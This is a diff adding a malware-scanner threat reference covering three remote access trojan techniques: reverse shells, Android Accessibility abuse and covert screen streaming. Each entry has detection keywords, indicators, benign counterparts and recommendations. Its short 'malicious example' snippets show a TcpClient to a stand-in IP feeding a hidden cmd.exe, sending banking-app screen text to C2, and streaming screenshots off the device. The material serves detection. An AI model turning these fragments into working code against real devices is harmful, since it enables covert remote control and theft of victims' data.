@@ -1,0 +1,44 @@
+# ByteLab Threat Reference Module: Remote Access Trojans (RATs)
+# Inert documentation, behavioral indicators, pseudocode, and benign disambiguation.
+
+[ENTRY]
+ID=RAT-001
+TITLE=Reverse Shell & Interactive Process Redirection
+CATEGORY=RAT
+DEFAULT_SEVERITY=CRITICAL
+KEYWORDS=ProcessBuilder,Runtime.getRuntime().exec,Process.Start,RedirectStandardInput,RedirectStandardOutput,TcpClient,Socket,/bin/sh,cmd.exe,powershell.exe
+DESCRIPTION=Establishes an interactive bidirectional tunnel between a remote socket and a local OS command shell so an external operator can execute arbitrary system commands.
+INDICATORS=Network socket stream piped directly into shell stdin/stdout/stderr; hidden window flags (CreateNoWindow = true, WindowStyle.Hidden); command loop awaiting remote payloads.
+MALICIOUS_EXAMPLE=using var client = new TcpClient("203.0.113.40", 4444); var psi = new ProcessStartInfo("cmd.exe") { RedirectStandardInput = true, RedirectStandardOutput = true, CreateNoWindow = true }; // Inert pseudocode
+BENIGN_EXAMPLE=ProcessBuilder("git", "status").directory(repoDir).start() // Local developer CLI invocation without remote socket input
+LEGITIMATE_EXPLANATIONS=Authorized SSH/terminal client apps, IDE build runners, or local ADB diagnostic tools explicitly launched by the user.
+RECOMMENDATION=Inspect where command arguments originate; reject or isolate binaries piping untrusted network input into OS command interpreters.
+[/ENTRY]
+
+[ENTRY]
+ID=RAT-002
+TITLE=Android Accessibility Service Remote Control Abuse
+CATEGORY=RAT
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=AccessibilityService,onAccessibilityEvent,performGlobalAction,GLOBAL_ACTION_BACK,ACTION_CLICK,TYPE_WINDOW_CONTENT_CHANGED,dispatchGesture
+DESCRIPTION=Uses Android Accessibility APIs not for assistive UI feedback, but to silently read screen text from banking/auth apps and inject synthetic clicks or gestures without user awareness.
+INDICATORS=AccessibilityService combined with C2 network polling, dynamic window-package targeting, or automated permission-dialog auto-clicking.
+MALICIOUS_EXAMPLE=if (event.packageName == "com.bank.app") { sendToC2(extractTextNodes(rootInActiveWindow)); node.performAction(ACTION_CLICK); } // Inert pseudocode
+BENIGN_EXAMPLE=Screen reader or password-autofill helper announcing focused UI labels locally with user-enabled Accessibility permission.
+LEGITIMATE_EXPLANATIONS=Legitimate screen readers, UI automation testers, and accessibility tools requested by the device owner.
+RECOMMENDATION=Correlate AccessibilityService usage with outbound network sinks and targeted package lists before classifying as malicious.
+[/ENTRY]
+
+[ENTRY]
+ID=RAT-003
+TITLE=Unauthorized Screen Capture & Remote Desktop Stream
+CATEGORY=RAT
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=MediaProjectionManager,createVirtualDisplay,ImageReader,Graphics.CopyFromScreen,BitBlt,Desktop.GetDesktopWindow
+DESCRIPTION=Continuously captures framebuffer screenshots and streams compressed frames over sockets or HTTP/WebSockets to a remote viewer without visible recording indicators.
+INDICATORS=Capture loop inside background service combined with socket/HTTP upload and no active user casting/sharing session.
+MALICIOUS_EXAMPLE=while (active) { Bitmap bmp = CopyScreen(); netStream.Write(CompressJpeg(bmp)); Thread.Sleep(250); } // Inert pseudocode
+BENIGN_EXAMPLE=User-initiated bug-report screenshot tool or local screen recorder saving media to user-chosen storage.
+LEGITIMATE_EXPLANATIONS=Authorized remote support tools (e.g., TeamViewer-style apps with explicit consent prompts) or game screenshot utilities.
+RECOMMENDATION=Verify explicit MediaProjection user-consent flows and verify whether captured frames leave the device.
+[/ENTRY]
